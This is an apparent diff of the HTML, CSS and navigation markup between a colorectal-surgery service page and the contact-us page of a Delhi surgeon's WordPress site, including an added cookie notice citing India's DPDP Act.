.elementor-icon-list-items.elementor-inline-items .elementor-icon-list-item:after{inset-inline-end:calc(-50px/2);}.elementor-1659 .elementor-element.elementor-element-d039e2f .elementor-icon-list-icon i{color:#2FC1FF;transition:color 0.3s;}.elementor-1659 .elementor-element.elementor-element-d039e2f .elementor-icon-list-icon svg{fill:#2FC1FF;transition:fill 0.3s;}.elementor-1659 .elementor-element.elementor-element-d039e2f{--e-icon-list-icon-size:22px;--icon-vertical-offset:0px;}.elementor-1659 .elementor-element.elementor-element-d039e2f .elementor-icon-list-item > .elementor-icon-list-text, .elementor-1659 .elementor-element.elementor-element-d039e2f .elementor-icon-list-item > a{font-family:"Poppins", Sans-serif;font-size:18px;}.elementor-1659 .elementor-element.elementor-element-d039e2f .elementor-icon-list-text{transition:color 0.3s;}.elementor-1659 .elementor-element.elementor-element-72a0fe0 .elementor-icon-list-items:not(.elementor-inline-items) .elementor-icon-list-item:not(:last-child){padding-block-end:calc(50px/2);}.elementor-1659 .elementor-element.elementor-element-72a0fe0 .elementor-icon-list-items:not(.elementor-inline-items) .elementor-icon-list-item:not(:first-child){margin-block-start:calc(50px/2);}.elementor-1659 .elementor-element.elementor-element-72a0fe0 .elementor-icon-list-items.elementor-inline-items .elementor-icon-list-item{margin-inline:calc(50px/2);}.elementor-1659 .elementor-element.elementor-element-72a0fe0 .elementor-icon-list-items.elementor-inline-items{margin-inline:calc(-50px/2);}.elementor-1659 .elementor-element.elementor-element-72a0fe0 .elementor-icon-list-items.elementor-inline-items .elementor-icon-list-item:after{inset-inline-end:calc(-50px/2);}.elementor-1659 .elementor-element.elementor-element-72a0fe0 .elementor-icon-list-icon i{color:#2FC1FF;transition:color 0.3s;}.elementor-1659 .elementor-element.elementor-element-72a0fe0 .elementor-icon-list-icon svg{fill:#2FC1FF;transition:fill 0.3s;}.elementor-1659 .elementor-element.elementor-element-72a0fe0{--e-icon-list-icon-size:22px;--icon-vertical-offset:0px;}.elementor-1659 .elementor-element.elementor-element-72a0fe0 .elementor-icon-list-item > .elementor-icon-list-text, .elementor-1659 .elementor-element.elementor-element-72a0fe0 .elementor-icon-list-item > a{font-family:"Poppins", Sans-serif;font-size:18px;}.elementor-1659 .elementor-element.elementor-element-72a0fe0 .elementor-icon-list-text{transition:color 0.3s;}.elementor-1659 .elementor-element.elementor-element-f0276ca iframe{height:310px;}.elementor-1659 .elementor-element.elementor-element-04660b0 > .elementor-element-populated{padding:0px 50px 0px 50px;}.elementor-1659 .elementor-element.elementor-element-4cb2077 > .elementor-widget-container{background-color:#000000;padding:40px 40px 25px 40px;}@media(max-width:1024px){.elementor-1659 .elementor-element.elementor-element-1f01039{padding:120px 120px 120px 120px;}.elementor-1659 .elementor-element.elementor-element-18078da{--spacer-size:12px;}.elementor-1659 .elementor-element.elementor-element-7132fb0{width:var( --container-widget-width, 469.333px );max-width:469.333px;--container-widget-width:469.333px;--container-widget-flex-grow:0;}.elementor-1659 .elementor-element.elementor-element-7132fb0 > .elementor-widget-container{margin:30px 30px 30px 30px;}.elementor-1659 .elementor-element.elementor-element-7132fb0 p{margin-block-end:50px;}.elementor-1659 .elementor-element.elementor-element-31bc994{--spacer-size:10px;}.elementor-1659 .elementor-element.elementor-element-d9def82{--spacer-size:20px;}.elementor-1659 .elementor-element.elementor-element-aba1f1b{--spacer-size:10px;}.elementor-1659 .elementor-element.elementor-element-3847ae9{--spacer-size:10px;}.elementor-1659 .elementor-element.elementor-element-7aea50b{width:var( --container-widget-width, 469.333px );max-width:469.333px;--container-widget-width:469.333px;--container-widget-flex-grow:0;}.elementor-1659 .elementor-element.elementor-element-7aea50b > .elementor-widget-container{margin:30px 30px 30px 30px;}.elementor-1659 .elementor-element.elementor-element-7aea50b p{margin-block-end:50px;}.elementor-1659 .elementor-element.elementor-element-7308a66 .elementskit-testimonial-slider{--ekit_testimonial_left_right_spacing:10px;}}@media(max-width:767px){.elementor-1659 .elementor-element.elementor-element-1f01039{padding:0px 0px 0px 0px;}.elementor-1659 .elementor-element.elementor-element-ca33609 > .elementor-widget-container{margin:0px 0px 0px 0px;padding:42px 42px 42px 42px;}.elementor-1659 .elementor-element.elementor-element-ca33609{text-align:center;}.elementor-1659 .elementor-element.elementor-element-ca33609 .elementor-heading-title{font-size:20px;}.elementor-1659 .elementor-element.elementor-element-e89df5c{--spacer-size:10px;}.elementor-1659 .elementor-element.elementor-element-61be2f0{text-align:center;}.elementor-1659 .elementor-element.elementor-element-18078da{--spacer-size:0px;}.elementor-1659 .elementor-element.elementor-element-7132fb0 > .elementor-widget-container{margin:7px 7px 7px 7px;}.elementor-1659 .elementor-element.elementor-element-7132fb0{text-align:center;font-size:15px;}.elementor-1659 .elementor-element.elementor-element-7132fb0 p{margin-block-end:0px;}.elementor-1659 .elementor-element.elementor-element-31bc994{--spacer-size:0px;}.elementor-1659 .elementor-element.elementor-element-d68a644{text-align:start;}.elementor-1659 .elementor-element.elementor-element-a9d5fa9 .elementor-divider-separator{width:30%;}.elementor-1659 .elementor-element.elementor-element-d9def82{--spacer-size:0px;}.elementor-1659 .elementor-element.elementor-element-00c3db7 .elementor-divider-separator{width:30%;}.elementor-1659 .elementor-element.elementor-element-aba1f1b{--spacer-size:0px;}.elementor-1659 .elementor-element.elementor-element-aabfda8{text-align:start;}.elementor-1659 .elementor-element.elementor-element-d2922ba .elementor-divider-separator{width:30%;}.elementor-1659 .elementor-element.elementor-element-3847ae9{--spacer-size:0px;}.elementor-1659 .elementor-element.elementor-element-4a5bbcf{text-align:start;}.elementor-1659 .elementor-element.elementor-element-ef420b3 .elementor-divider-separator{width:30%;}.elementor-1659 .elementor-element.elementor-element-7aea50b > .elementor-widget-container{margin:7px 7px 7px 7px;}.elementor-1659 .elementor-element.elementor-element-7aea50b{text-align:center;font-size:15px;}.elementor-1659 .elementor-element.elementor-element-7aea50b p{margin-block-end:0px;}.elementor-1659 .elementor-element.elementor-element-9ff9a96{--spacer-size:20px;}.elementor-1659 .elementor-element.elementor-element-76e37a6 > .elementor-widget-container{margin:0px 0px 0px 0px;padding:0px 0px 0px 0px;}.elementor-1659 .elementor-element.elementor-element-76e37a6{text-align:center;}.elementor-1659 .elementor-element.elementor-element-76e37a6 .elementor-heading-title{font-size:20px;}.elementor-1659 .elementor-element.elementor-element-e8cb680 .elementor-divider-separator{width:30%;}.elementor-1659 .elementor-element.elementor-element-e8cb680 .elementor-divider{padding-block-start:2px;padding-block-end:2px;}.elementor-1659 .elementor-element.elementor-element-605d091 .elementor-heading-title{font-size:30px;}.elementor-1659 .elementor-element.elementor-element-7308a66 .elementskit-testimonial-slider{--ekit_testimonial_left_right_spacing:10px;}.elementor-1659 .elementor-element.elementor-element-14a75f5 > .elementor-widget-container{margin:-15px -15px -15px -15px;padding:0px 0px 0px 0px;}.elementor-1659 .elementor-element.elementor-element-14a75f5{text-align:center;}.elementor-1659 .elementor-element.elementor-element-5fb2e5d .elementor-divider-separator{width:15%;}.elementor-1659 .elementor-element.elementor-element-5fb2e5d .elementor-divider{padding-block-start:2px;padding-block-end:2px;}.elementor-1659 .elementor-element.elementor-element-f514153{width:100%;max-width:100%;}.elementor-1659 .elementor-element.elementor-element-f514153 > .elementor-widget-container{padding:0px 0px 0px 0px;}.elementor-1659 .elementor-element.elementor-element-f514153 .elementskit-accordion .elementskit-card:not(:last-child){margin-bottom:10px;}.elementor-1659 .elementor-element.elementor-element-2a5a299 .elementor-heading-title{font-size:30px;}.elementor-1659 .elementor-element.elementor-element-123294c{margin-top:0px;margin-bottom:0px;padding:20px 20px 50px 20px;}.elementor-1659 .elementor-element.elementor-element-a2de077 > .elementor-widget-container{margin:0px 0px 0px 0px;padding:0px 0px 0px 0px;}.elementor-1659 .elementor-element.elementor-element-a2de077{--e-icon-list-icon-size:22px;--icon-vertical-offset:-15px;}.elementor-1659 .elementor-element.elementor-element-a2de077 .elementor-icon-list-item > .elementor-icon-list-text, .elementor-1659 .elementor-element.elementor-element-a2de077 .elementor-icon-list-item > a{font-size:15px;}.elementor-1659 .elementor-element.elementor-element-d039e2f{--e-icon-list-icon-size:21px;}.elementor-1659 .elementor-element.elementor-element-d039e2f .elementor-icon-list-item > .elementor-icon-list-text, .elementor-1659 .elementor-element.elementor-element-d039e2f .elementor-icon-list-item > a{font-size:15px;}.elementor-1659 .elementor-element.elementor-element-72a0fe0 > .elementor-widget-container{margin:0px 0px 0px 0px;padding:0px 0px 0px 0px;}.elementor-1659 .elementor-element.elementor-element-72a0fe0{--e-icon-list-icon-size:21px;}.elementor-1659 .elementor-element.elementor-element-72a0fe0 .elementor-icon-list-item > .elementor-icon-list-text, .elementor-1659 .elementor-element.elementor-element-72a0fe0 .elementor-icon-list-item > a{font-size:15px;}.elementor-1659 .elementor-element.elementor-element-04660b0 > .elementor-element-populated{padding:0px 0px 0px 0px;}.elementor-1659 .elementor-element.elementor-element-4cb2077 > .elementor-widget-container{margin:30px 0px 0px 0px;padding:20px 20px 05px 20px;}}
+.elementor-312 .elementor-element.elementor-element-122ebf0:not(.elementor-motion-effects-element-type-background), .elementor-312 .elementor-element.elementor-element-122ebf0 > .elementor-motion-effects-container > .elementor-motion-effects-layer{background-image:url("/wp-content/uploads/2025/04/contact-us-page-image.webp");background-position:center center;background-repeat:no-repeat;background-size:cover;}.elementor-312 .elementor-element.elementor-element-122ebf0{transition:background 0.3s, border 0.3s, border-radius 0.3s, box-shadow 0.3s;padding:150px 150px 150px 150px;}.elementor-312 .elementor-element.elementor-element-122ebf0 > .elementor-background-overlay{transition:background 0.3s, border-radius 0.3s, opacity 0.3s;}.elementor-312 .elementor-element.elementor-element-5340f2f > .elementor-widget-container{margin:0px 0px 0px 0px;padding:0px 0px 0px 0px;}.elementor-312 .elementor-element.elementor-element-5340f2f{text-align:center;}.elementor-312 .elementor-element.elementor-element-5340f2f .elementor-heading-title{font-size:40px;text-shadow:0px 0px 0px rgba(0,0,0,0.3);color:var( --e-global-color-astglobalcolor5 );}.elementor-312 .elementor-element.elementor-element-b5622f3{--spacer-size:30px;}.elementor-312 .elementor-element.elementor-element-7e17518 > .elementor-widget-container{margin:0px 0px -29px 0px;padding:0px 0px 0px 0px;}.elementor-312 .elementor-element.elementor-element-7e17518{text-align:center;color:var( --e-global-color-astglobalcolor1 );}.elementor-312 .elementor-element.elementor-element-b85fc9c > .elementor-widget-container{margin:-19px 0px 0px 0px;padding:0px 0px 0px 0px;}.elementor-312 .elementor-element.elementor-element-b85fc9c{text-align:center;}.elementor-312 .elementor-element.elementor-element-8c96ee5 > .elementor-shape-bottom .elementor-shape-fill{fill:#02066F;}.elementor-312 .elementor-element.elementor-element-8c96ee5 > .elementor-shape-bottom svg{width:calc(100% + 1.3px);height:90px;}.elementor-312 .elementor-element.elementor-element-8c96ee5{margin-top:0px;margin-bottom:0px;}.elementor-312 .elementor-element.elementor-element-f2b6108 > .elementor-element-populated{border-style:solid;border-color:var( --e-global-color-astglobalcolor1 );text-align:center;margin:20px 20px 20px 20px;--e-column-margin-right:20px;--e-column-margin-left:20px;padding:20px 40px 20px 40px;}.elementor-312 .elementor-element.elementor-element-f2b6108 > .elementor-element-populated, .elementor-312 .elementor-element.elementor-element-f2b6108 > .elementor-element-populated > .elementor-background-overlay, .elementor-312 .elementor-element.elementor-element-f2b6108 > .elementor-background-slideshow{border-radius:20px 20px 20px 20px;}.elementor-312 .elementor-element.elementor-element-3db54ab .elementor-icon-wrapper{text-align:center;}.elementor-312 .elementor-element.elementor-element-3db54ab.elementor-view-stacked .elementor-icon{background-color:#02066F;}.elementor-312 .elementor-element.elementor-element-3db54ab.elementor-view-framed .elementor-icon, .elementor-312 .elementor-element.elementor-element-3db54ab.elementor-view-default .elementor-icon{color:#02066F;border-color:#02066F;}.elementor-312 .elementor-element.elementor-element-3db54ab.elementor-view-framed .elementor-icon, .elementor-312 .elementor-element.elementor-element-3db54ab.elementor-view-default .elementor-icon svg{fill:#02066F;}.elementor-312 .elementor-element.elementor-element-3db54ab .elementor-icon{font-size:30px;}.elementor-312 .elementor-element.elementor-element-3db54ab .elementor-icon svg{height:30px;}.elementor-312 .elementor-element.elementor-element-eb1d78e{text-align:center;}.elementor-312 .elementor-element.elementor-element-3fc2bf1{text-align:center;}.elementor-312 .elementor-element.elementor-element-01165e7 > .elementor-element-populated{border-style:solid;border-color:var( --e-global-color-astglobalcolor1 );margin:20px 20px 20px 20px;--e-column-margin-right:20px;--e-column-margin-left:20px;padding:20px 40px 20px 40px;}.elementor-312 .elementor-element.elementor-element-01165e7 > .elementor-element-populated, .elementor-312 .elementor-element.elementor-element-01165e7 > .elementor-element-populated > .elementor-background-overlay, .elementor-312 .elementor-element.elementor-element-01165e7 > .elementor-background-slideshow{border-radius:20px 20px 20px 20px;}.elementor-312 .elementor-element.elementor-element-b15148c .elementor-icon-wrapper{text-align:center;}.elementor-312 .elementor-element.elementor-element-b15148c.elementor-view-stacked .elementor-icon{background-color:#02066F;}.elementor-312 .elementor-element.elementor-element-b15148c.elementor-view-framed .elementor-icon, .elementor-312 .elementor-element.elementor-element-b15148c.elementor-view-default .elementor-icon{color:#02066F;border-color:#02066F;}.elementor-312 .elementor-element.elementor-element-b15148c.elementor-view-framed .elementor-icon, .elementor-312 .elementor-element.elementor-element-b15148c.elementor-view-default .elementor-icon svg{fill:#02066F;}.elementor-312 .elementor-element.elementor-element-b15148c .elementor-icon{font-size:30px;}.elementor-312 .elementor-element.elementor-element-b15148c .elementor-icon svg{height:30px;}.elementor-312 .elementor-element.elementor-element-8dffb47{text-align:center;}.elementor-312 .elementor-element.elementor-element-6ed546a{text-align:center;}.elementor-312 .elementor-element.elementor-element-947218b > .elementor-element-populated{border-style:solid;border-color:var( --e-global-color-astglobalcolor1 );margin:20px 20px 20px 20px;--e-column-margin-right:20px;--e-column-margin-left:20px;padding:20px 40px 20px 40px;}.elementor-312 .elementor-element.elementor-element-947218b > .elementor-element-populated, .elementor-312 .elementor-element.elementor-element-947218b > .elementor-element-populated > .elementor-background-overlay, .elementor-312 .elementor-element.elementor-element-947218b > .elementor-background-slideshow{border-radius:20px 20px 20px 20px;}.elementor-312 .elementor-element.elementor-element-6484c8c .elementor-icon-wrapper{text-align:center;}.elementor-312 .elementor-element.elementor-element-6484c8c.elementor-view-stacked .elementor-icon{background-color:#02066F;}.elementor-312 .elementor-element.elementor-element-6484c8c.elementor-view-framed .elementor-icon, .elementor-312 .elementor-element.elementor-element-6484c8c.elementor-view-default .elementor-icon{color:#02066F;border-color:#02066F;}.elementor-312 .elementor-element.elementor-element-6484c8c.elementor-view-framed .elementor-icon, .elementor-312 .elementor-element.elementor-element-6484c8c.elementor-view-default .elementor-icon svg{fill:#02066F;}.elementor-312 .elementor-element.elementor-element-6484c8c .elementor-icon{font-size:30px;}.elementor-312 .elementor-element.elementor-element-6484c8c .elementor-icon svg{height:30px;}.elementor-312 .elementor-element.elementor-element-dfae785{text-align:center;}.elementor-312 .elementor-element.elementor-element-a93d322{text-align:center;}.elementor-312 .elementor-element.elementor-element-36881d2{--spacer-size:30px;}.elementor-312 .elementor-element.elementor-element-d9510e4 iframe{height:482px;}@media(max-width:1024px){.elementor-312 .elementor-element.elementor-element-122ebf0{padding:120px 120px 120px 120px;}}@media(max-width:767px){.elementor-312 .elementor-element.elementor-element-122ebf0{padding:0px 0px 0px 0px;}.elementor-312 .elementor-element.elementor-element-5340f2f > .elementor-widget-container{margin:0px 0px 0px 0px;padding:42px 42px 42px 42px;}.elementor-312 .elementor-element.elementor-element-5340f2f{text-align:center;}.elementor-312 .elementor-element.elementor-element-5340f2f .elementor-heading-title{font-size:20px;}}
 </style>
 <link rel='stylesheet' id='font-awesome-5-all-css' href='/wp-content/plugins/elementor/assets/lib/font-awesome/css/all.min.css?ver=4.1.1' media='all' />
 <link rel='stylesheet' id='font-awesome-4-shim-css' href='/wp-content/plugins/elementor/assets/lib/font-awesome/css/v4-shims.min.css?ver=4.1.1' media='all' />
 <link rel='stylesheet' id='widget-heading-css' href='/wp-content/plugins/elementor/assets/css/widget-heading.min.css?ver=4.1.1' media='all' />
 <link rel='stylesheet' id='widget-spacer-css' href='/wp-content/plugins/elementor/assets/css/widget-spacer.min.css?ver=4.1.1' media='all' />
-<link rel='stylesheet' id='widget-image-css' href='/wp-content/plugins/elementor/assets/css/widget-image.min.css?ver=4.1.1' media='all' />
-<link rel='stylesheet' id='widget-divider-css' href='/wp-content/plugins/elementor/assets/css/widget-divider.min.css?ver=4.1.1' media='all' />
-<link rel='stylesheet' id='e-animation-bob-css' href='/wp-content/plugins/elementor/assets/lib/animations/styles/e-animation-bob.min.css?ver=4.1.1' media='all' />
-<link rel='stylesheet' id='swiper-css' href='/wp-content/plugins/elementor/assets/lib/swiper/v8/css/swiper.min.css?ver=8.4.5' media='all' />
-<link rel='stylesheet' id='widget-icon-list-css' href='/wp-content/plugins/elementor/assets/css/widget-icon-list.min.css?ver=4.1.1' media='all' />
+<link rel='stylesheet' id='e-shapes-css' href='/wp-content/plugins/elementor/assets/css/conditionals/shapes.min.css?ver=4.1.1' media='all' />
 <link rel='stylesheet' id='widget-google_maps-css' href='/wp-content/plugins/elementor/assets/css/widget-google_maps.min.css?ver=4.1.1' media='all' />
 <link rel='stylesheet' id='ekit-widget-styles-css' href='/wp-content/plugins/elementskit-lite/widgets/init/assets/css/widget-styles.css?ver=3.9.7' media='all' />
 <link rel='stylesheet' id='ekit-responsive-css' href='/wp-content/plugins/elementskit-lite/widgets/init/assets/css/responsive.css?ver=3.9.7' media='all' />
 <link rel='stylesheet' id='elementor-gf-local-roboto-css' href='/wp-content/uploads/elementor/google-fonts/css/roboto.css?ver=1742289795' media='all' />
 <link rel='stylesheet' id='elementor-gf-local-robotoslab-css' href='/wp-content/uploads/elementor/google-fonts/css/robotoslab.css?ver=1742289807' media='all' />
-<link rel='stylesheet' id='elementor-gf-local-poppins-css' href='/wp-content/uploads/elementor/google-fonts/css/poppins.css?ver=1742289813' media='all' />
 <link rel='stylesheet' id='elementor-icons-ekiticons-css' href='/wp-content/plugins/elementskit-lite/modules/elementskit-icon-pack/assets/css/ekiticons.css?ver=3.9.7' media='all' />
 <script type='text/javascript'>
 		var elementskit = {
@@ -166,11 +157,11 @@ window._wpemojiSettings = {"baseUrl":"https:\/\/s.w.org\/images\/core\/emoji\/16
 		</script><script src="/wp-includes/js/jquery/jquery.min.js?ver=3.7.1" id="jquery-core-js"></script>
 <script src="/wp-includes/js/jquery/jquery-migrate.min.js?ver=3.4.1" id="jquery-migrate-js"></script>
 <script src="/wp-content/plugins/elementor/assets/lib/font-awesome/js/v4-shims.min.js?ver=4.1.1" id="font-awesome-4-shim-js"></script>
-<link rel="https://api.w.org/" href="/wp-json/" /><link rel="alternate" title="JSON" type="application/json" href="/wp-json/wp/v2/pages/1659" /><link rel="EditURI" type="application/rsd+xml" title="RSD" href="/xmlrpc.php?rsd" />
+<link rel="https://api.w.org/" href="/wp-json/" /><link rel="alternate" title="JSON" type="application/json" href="/wp-json/wp/v2/pages/312" /><link rel="EditURI" type="application/rsd+xml" title="RSD" href="/xmlrpc.php?rsd" />
 <meta name="generator" content="WordPress 6.8.5" />
-<link rel='shortlink' href='/?p=1659' />
-<link rel="alternate" title="oEmbed (JSON)" type="application/json+oembed" href="/wp-json/oembed/1.0/embed?url=https%3A%2F%2Fpawanindralal.com%2Fservices%2Fcolorectal-surgeon-in-delhi%2F" />
-<link rel="alternate" title="oEmbed (XML)" type="text/xml+oembed" href="/wp-json/oembed/1.0/embed?url=https%3A%2F%2Fpawanindralal.com%2Fservices%2Fcolorectal-surgeon-in-delhi%2F&#038;format=xml" />
+<link rel='shortlink' href='/?p=312' />
+<link rel="alternate" title="oEmbed (JSON)" type="application/json+oembed" href="/wp-json/oembed/1.0/embed?url=https%3A%2F%2Fpawanindralal.com%2Fcontact-us%2F" />
+<link rel="alternate" title="oEmbed (XML)" type="text/xml+oembed" href="/wp-json/oembed/1.0/embed?url=https%3A%2F%2Fpawanindralal.com%2Fcontact-us%2F&#038;format=xml" />
 <style>
         body {
             margin: 0;
@@ -323,6 +314,15 @@ window._wpemojiSettings = {"baseUrl":"https:\/\/s.w.org\/images\/core\/emoji\/16
             window.open('https://wa.me/+919891209609', '_blank');
         }
     </script>
+
+<div id="dpdp-cookie-banner" class="dpdp-cookie-banner" role="region" aria-label="Privacy and Cookie Notice" hidden>
+  <div class="dpdp-cookie-inner">
+    <p class="dpdp-cookie-text">We use essential cookies and process enquiry data solely to respond to your consultation requests in accordance with India&rsquo;s <strong>DPDP Act, 2023</strong>. Read our <a href="/privacy-policy/">Privacy Policy</a>.</p>
+    <div class="dpdp-cookie-actions">
+      <button type="button" id="dpdp-cookie-accept" class="dpdp-cookie-btn">Accept &amp; Continue</button>
+    </div>
+  </div>
+</div>
 </body>
 <meta name="generator" content="Elementor 4.1.1; features: e_font_icon_svg, additional_custom_breakpoints; settings: css_print_method-internal, google_font-enabled, font_display-swap">
 			<style>
@@ -463,7 +463,7 @@ body {
 		</style>
 		</head>
 
-<body itemtype='https://schema.org/WebPage' itemscope='itemscope' class="wp-singular page-template-default page page-id-1659 page-child parent-pageid-310 wp-custom-logo wp-embed-responsive wp-theme-astra ast-desktop ast-page-builder-template ast-no-sidebar astra-4.13.1 ast-single-post ast-inherit-site-logo-transparent ast-theme-transparent-header ast-hfb-header elementor-default elementor-kit-307 elementor-page elementor-page-1659">
+<body itemtype='https://schema.org/WebPage' itemscope='itemscope' class="wp-singular page-template-default page page-id-312 wp-custom-logo wp-embed-responsive wp-theme-astra ast-desktop ast-page-builder-template ast-no-sidebar astra-4.13.1 ast-single-post ast-inherit-site-logo-transparent ast-theme-transparent-header ast-hfb-header elementor-default elementor-kit-307 elementor-page elementor-page-312">
 			<script>
 			(function(){var w=document.documentElement.clientWidth;if(w>0&&w<=921){document.body.classList.add('ast-header-break-point');document.body.classList.remove('ast-desktop');}})();
 			</script>
@@ -497,7 +497,7 @@ class="hfeed site" id="page">
 			<div class="ast-main-header-bar-alignment"><div class="main-header-bar-navigation"><nav class="site-navigation ast-flex-grow-1 navigation-accessibility site-header-focus-item" id="primary-site-navigation-desktop" aria-label="Primary Site Navigation" itemtype="https://schema.org/SiteNavigationElement" itemscope="itemscope"><div class="main-navigation ast-inline-flex"><ul id="ast-hf-menu-1" class="main-header-menu ast-menu-shadow ast-nav-menu ast-flex  submenu-with-border stack-on-mobile"><li id="menu-item-317" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-home menu-item-317"><a href="/" class="menu-link">Home</a></li>
 <li id="menu-item-1726" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-1726"><a href="/about/" class="menu-link">About</a></li>
 <li id="menu-item-1737" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-1737"><a href="/blog/" class="menu-link">Blog</a></li>
-<li id="menu-item-2173" class="menu-item menu-item-type-post_type menu-item-object-page current-page-ancestor current-menu-ancestor current-menu-parent current-page-parent current_page_parent current_page_ancestor menu-item-has-children menu-item-2173"><a aria-expanded="false" href="/services/" class="menu-link">Services<span role="button" class="dropdown-menu-toggle ast-header-navigation-arrow" tabindex="0" aria-expanded="false" aria-label="Menu Toggle" aria-haspopup="true"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
+<li id="menu-item-2173" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-has-children menu-item-2173"><a aria-expanded="false" href="/services/" class="menu-link">Services<span role="button" class="dropdown-menu-toggle ast-header-navigation-arrow" tabindex="0" aria-expanded="false" aria-label="Menu Toggle" aria-haspopup="true"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
                 <path d="M57.5,38.193l12.5,12.5l12.5-12.5l-2.5-2.5l-10,10l-10-10L57.5,38.193z" />
                 </svg></span></span></a><button class="ast-menu-toggle" aria-expanded="false" aria-label="Toggle Menu"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
                 <path d="M57.5,38.193l12.5,12.5l12.5-12.5l-2.5-2.5l-10,10l-10-10L57.5,38.193z" />
@@ -512,7 +512,7 @@ class="hfeed site" id="page">
 	<li id="menu-item-1720" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-1720"><a href="/services/appendix-surgeon-in-delhi/" class="menu-link"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
                 <path d="M57.5,38.193l12.5,12.5l12.5-12.5l-2.5-2.5l-10,10l-10-10L57.5,38.193z" />
                 </svg></span>Appendix Surgery</a></li>
-	<li id="menu-item-1721" class="menu-item menu-item-type-post_type menu-item-object-page current-menu-item page_item page-item-1659 current_page_item menu-item-1721"><a href="/services/colorectal-surgeon-in-delhi/" aria-current="page" class="menu-link"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
+	<li id="menu-item-1721" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-1721"><a href="/services/colorectal-surgeon-in-delhi/" class="menu-link"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
                 <path d="M57.5,38.193l12.5,12.5l12.5-12.5l-2.5-2.5l-10,10l-10-10L57.5,38.193z" />
                 </svg></span>Colorectal Surgery</a></li>
 	<li id="menu-item-1722" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-1722"><a href="/services/hernia-surgeon-in-delhi/" class="menu-link"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
@@ -526,7 +526,7 @@ class="hfeed site" id="page">
                 </svg></span>More Services</a></li>
 </ul>
 </li>
-<li id="menu-item-1725" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-1725"><a href="/contact-us/" class="menu-link">Contact Us</a></li>
+<li id="menu-item-1725" class="menu-item menu-item-type-post_type menu-item-object-page current-menu-item page_item page-item-312 current_page_item menu-item-1725"><a href="/contact-us/" aria-current="page" class="menu-link">Contact Us</a></li>
 </ul></div></nav></div></div>		</div>
 									</div>
 																			<div class="site-header-primary-section-right site-header-section ast-flex ast-grid-right-section">
@@ -575,7 +575,7 @@ class="hfeed site" id="page">
 			<div class="ast-main-header-bar-alignment"><div class="main-header-bar-navigation"><nav class="site-navigation ast-flex-grow-1 navigation-accessibility site-header-focus-item" id="ast-mobile-site-navigation" aria-label="Site Navigation: Main Menu" itemtype="https://schema.org/SiteNavigationElement" itemscope="itemscope"><div class="main-navigation"><ul id="ast-hf-mobile-menu" class="main-header-menu ast-nav-menu ast-flex  submenu-with-border astra-menu-animation-fade  stack-on-mobile"><li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-home menu-item-317"><a href="/" class="menu-link">Home</a></li>
 <li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-1726"><a href="/about/" class="menu-link">About</a></li>
 <li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-1737"><a href="/blog/" class="menu-link">Blog</a></li>
-<li class="menu-item menu-item-type-post_type menu-item-object-page current-page-ancestor current-menu-ancestor current-menu-parent current-page-parent current_page_parent current_page_ancestor menu-item-has-children menu-item-2173"><a aria-expanded="false" href="/services/" class="menu-link">Services<span role="button" class="dropdown-menu-toggle ast-header-navigation-arrow" tabindex="0" aria-expanded="false" aria-label="Menu Toggle" aria-haspopup="true"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
+<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-has-children menu-item-2173"><a aria-expanded="false" href="/services/" class="menu-link">Services<span role="button" class="dropdown-menu-toggle ast-header-navigation-arrow" tabindex="0" aria-expanded="false" aria-label="Menu Toggle" aria-haspopup="true"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
                 <path d="M57.5,38.193l12.5,12.5l12.5-12.5l-2.5-2.5l-10,10l-10-10L57.5,38.193z" />
